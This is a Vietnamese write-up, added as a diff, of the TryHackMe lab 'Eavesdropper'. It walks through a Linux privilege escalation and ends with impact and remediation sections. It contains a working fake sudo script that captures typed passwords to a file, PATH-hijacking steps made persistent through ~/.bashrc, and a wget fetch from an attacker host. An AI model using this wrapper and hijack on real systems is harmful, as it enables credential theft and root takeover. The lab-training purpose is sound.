@@ -1,0 +1,170 @@
+---
+title: 'Eavesdropper'
+description: 'Một routine chạy với quyền cao gọi sudo theo tên thay vì theo đường dẫn tuyệt đối, nên frank đầu độc PATH của chính mình, cài một sudo giả ghi lại mật khẩu được gõ vào, rồi dùng mật khẩu cleartext đó để lên root.'
+date: 2026-04-02
+platform: tryhackme
+room: 'Eavesdropper'
+roomUrl: 'https://tryhackme.com/room/eavesdropper'
+difficulty: medium
+tags:
+  - 'linux'
+  - 'privesc'
+  - 'sudo'
+vulnClasses:
+  - 'executable path hijacking'
+translation: done
+draft: false
+---
+
+## **Eavesdropper — Đánh Cắp Mật Khẩu** **`sudo`** **Dạng Cleartext Bằng Một Wrapper Chiếm Quyền PATH**
+
+_Một walkthrough của phòng "Eavesdropper" trên TryHackMe. Bắt đầu từ chỗ đứng chân (foothold) qua SSH dưới quyền người dùng thấp_ _`frank`\*\*, ta quan sát bảng tiến trình bằng_ _`pspy`_ _và bắt được một routine chạy với quyền cao gọi_ _`sudo`_ _theo tên thay vì theo đường dẫn tuyệt đối. Bằng cách đầu độc_ _`PATH`_ _của_ _`frank`_ _và cài một wrapper_ _`sudo`_ _giả, ta tóm được mật khẩu mà routine đó gõ vào — dạng cleartext — rồi dùng nó để lên root._
+
+> Eavesdropper là phòng huấn luyện được cấp phép trên TryHackMe; mọi thao tác ở đây đều thực hiện trên một mục tiêu luyện tập hợp pháp. Mật khẩu bắt được và flag root đã được che. Các giá trị hiển thị dưới dạng `<redacted>` hoặc `flag{<redacted>}` là thật trên máy nhưng được giữ kín ở đây.
+
+---
+
+### **TL;DR**
+
+<Callout type="tldr">
+
+SSH vào với tư cách `frank` bằng private key lấy được ở giai đoạn trước → chạy `pspy64` và phát hiện một routine phía root thực thi `sudo cat /etc/shadow` **theo tên, không phải theo đường dẫn tuyệt đối** → `frank` tự kiểm soát `PATH` của mình, nên chèn một thư mục ghi được lên đầu và thả vào đó một `sudo` giả ghi lại bất kỳ mật khẩu nào được gõ vào `/tmp/passwd.txt` → giữ cho thay đổi `PATH` tồn tại qua các lần đăng nhập bằng cách viết nó vào `~/.bashrc` → routine chạy lại và wrapper của ta chặn được mật khẩu của `frank` ở dạng cleartext → `sudo su` với mật khẩu đó → **root**.
+
+Một lệnh được gọi mà không có đường dẫn đầy đủ, cộng với một `PATH` mà người dùng ghi được, là đủ để rút một mật khẩu ngay trong phiên làm việc của người khác.
+
+</Callout>
+
+### **Mục tiêu**
+
+```bash
+export IP=<target-ip>
+```
+
+Ta vào máy qua SSH với tư cách `frank`, dùng một private key đã lấy được ở giai đoạn trước của phòng:
+
+```bash
+chmod 600 id-rsa-1647296932800.id-rsa
+ssh -i id-rsa-1647296932800.id-rsa frank@$IP
+```
+
+```text
+Welcome to Ubuntu 20.04.4 LTS (GNU/Linux 5.4.0-96-generic x86_64)
+...
+Last login: Thu Apr  2 07:47:29 2026 from 10.x.x.x
+frank@workstation:~$
+```
+
+`frank` là một người dùng UID 1000 bình thường, không có quyền `sudo` rõ ràng nào để lạm dụng trực tiếp. Câu hỏi thú vị là còn thứ _gì khác_ đang chạy trên máy trong khi ta đăng nhập — và dòng last login đó, đến từ một host nội bộ khác, là manh mối cho thấy có thứ gì đó tự động cứ liên tục chạm vào tài khoản này.
+
+### **Lỗ hổng — một routine quyền cao gọi** **`sudo`** **theo tên**
+
+Để theo dõi hoạt động nền mà không cần root, ta kéo `pspy` (một công cụ rình tiến trình, không cần quyền) về máy và chạy nó:
+
+```bash
+# attacker
+python3 -m http.server 8000
+```
+
+```bash
+# on the target
+wget http://$ATTACKER_IP:8000/pspy64
+chmod +x pspy64
+./pspy64
+```
+
+Quan sát luồng sự kiện, một chuỗi do root sở hữu chạy mỗi khi một phiên bắt đầu và kết thúc ở dòng này:
+
+```text
+2026/04/02 07:51:20 CMD: UID=0  PID=581  | sudo cat /etc/shadow
+```
+
+<Callout type="insight">
+
+Chi tiết quan trọng không phải là _việc_ `sudo cat /etc/shadow` chạy — mà là **cách** nó được gọi. Routine gọi `sudo` (và `cat`) **theo tên**, dựa vào `PATH` để phân giải chúng, thay vì `/usr/bin/sudo` và `/bin/cat`. Bất cứ khi nào một tiến trình quyền cao phân giải tên chương trình qua một `PATH` mà người dùng quyền thấp có thể tác động, chính người dùng đó quyết định binary nào thực sự chạy. Và vì `sudo` đọc mật khẩu từ prompt của nó, một `sudo` giả không chỉ được thực thi — nó còn được _trao tận tay mật khẩu_.
+
+</Callout>
+
+### **Bước 1 — cài một** **`sudo`** **giả ghi lại mật khẩu**
+
+Wrapper này bắt chước prompt mật khẩu của `sudo`, lưu lại bất kỳ thứ gì được gõ vào, rồi thoát. Chỉ vài dòng là đủ:
+
+```bash
+cat > /tmp/sudo <<'EOF'
+#!/usr/bin/bash
+read -sp 'Password: ' Password    # read the password the caller types
+echo $Password > /tmp/passwd.txt   # stash it where we can read it
+EOF
+chmod +x /tmp/sudo
+```
+
+Sau đó đặt `/tmp` lên trước các binary thật trong `PATH`:
+
+```bash
+export PATH=/tmp:$PATH
+```
+
+### **Bước 2 — làm cho vụ chiếm quyền sống sót qua một lần đăng nhập mới**
+
+`export PATH=...` chỉ ảnh hưởng đến shell hiện tại, nhưng routine quyền cao lại chạy trong các phiên _login_ của `frank`, nơi `PATH` bị đặt lại về mặc định. Cách khắc phục là nướng `PATH` đã bị đầu độc vào chính `~/.bashrc` của `frank` — tệp chạy mỗi lần đăng nhập — và chuyển wrapper đến một nơi ổn định:
+
+```bash
+# ~/.bashrc — add this as the first non-comment line
+PATH=/home/frank:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin:/usr/games:/usr/local/games:/snap/bin
+```
+
+```bash
+mv /tmp/sudo /home/frank/sudo
+```
+
+Giờ mỗi phiên `frank` mới sẽ phân giải `sudo` thành `/home/frank/sudo` trước. Đăng xuất rồi đăng nhập lại để kích hoạt.
+
+### **Bước 3 — thu mật khẩu, trở thành root**
+
+Sau khi routine chạy lại, wrapper đã ghi ra mật khẩu mà nó được đưa:
+
+```bash
+cat /tmp/passwd.txt
+# -> <redacted>
+```
+
+Đó chính là mật khẩu của `frank` — đúng thứ mà `sudo` thật cần. Trao nó cho binary gốc và bước lên:
+
+```bash
+/usr/bin/sudo su
+[sudo] password for frank:
+root@workstation:/tmp# cat /root/flag.txt
+flag{<redacted>}
+```
+
+Foothold với tư cách `frank` → `pspy` → `sudo` bị chiếm quyền PATH → mật khẩu bắt được → root.
+
+### **Tác động**
+
+<Callout type="critical">
+
+**Cao — CVSS 3.1 7.8** (`AV:L/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:H`). Một người dùng cục bộ, quyền thấp leo thẳng lên root đầy đủ:
+
+- Một routine quyền cao phân giải `sudo` qua một `PATH` mà người dùng mục tiêu kiểm soát, nên người dùng đó chọn binary chạy với đầu vào của routine.
+- Wrapper bị chiếm quyền tóm được một **mật khẩu cleartext** do luồng quyền cao gõ vào — rò rỉ credential chồng lên khả năng thực thi mã.
+- Mật khẩu lấy được mở khóa `sudo` thật, trao toàn quyền kiểm soát host.
+
+</Callout>
+
+### **Khuyến nghị khắc phục**
+
+<Callout type="fix">
+
+1. **Gọi chương trình bằng đường dẫn tuyệt đối trong các script quyền cao và job cron/login** (`/usr/bin/sudo`, `/bin/cat`), và đặt một `PATH` đã biết là an toàn ở đầu mỗi script như vậy thay vì kế thừa từ bên gọi.
+2. **Đừng bao giờ để một tiến trình quyền cao kế thừa** **`PATH`** **hay môi trường của người dùng quyền thấp.** Khi một routine buộc phải hành động trong ngữ cảnh của một người dùng, hãy làm sạch môi trường trước (`env -i`, `secure_path` của sudo).
+3. **Đừng đưa credential thật cho các helper được phân giải theo tên.** Nếu một luồng tự động buộc phải xác thực, hãy dùng một cơ chế không tương tác và có thể kiểm toán, thay vì gõ một mật khẩu mà bất kỳ wrapper nào trên `PATH` cũng đọc được.
+
+</Callout>
+
+### **Điểm rút ra**
+
+- **Một tên lệnh trần là một quyết định tin cậy.** `sudo` và `/usr/bin/sudo` không phải là cùng một thứ đối với một tiến trình quyền cao — cái đầu tiên đi hỏi `PATH`, và `PATH` thì có thể nói dối.
+- **`pspy`** **biến cái vô hình thành hữu hình.** Bắt được routine không cần root; chỉ cần quan sát bảng tiến trình là lộ ra toàn bộ đường leo thang.
+- **Prompt tương tác thì rò rỉ.** Khoảnh khắc một luồng quyền cao gõ một bí mật vào một chương trình mà bạn có thể thay thế, bí mật đó là của bạn — không cần crack gì cả.
+- **`~/.bashrc`** **là lãnh địa thực thi được.** Bất cứ thứ gì đọc nó lúc đăng nhập đều tôn trọng `PATH` của bạn, và đó chính là thứ khiến vụ chiếm quyền trở nên dai dẳng.
+
+Cảm ơn bạn đã đọc. Eavesdropper là một lời nhắc gọn gàng rằng leo thang đặc quyền không phải lúc nào cũng cần một CVE — đôi khi chỉ là thiếu một `/usr/bin/` và một mật khẩu gõ nhầm vào `sudo`.
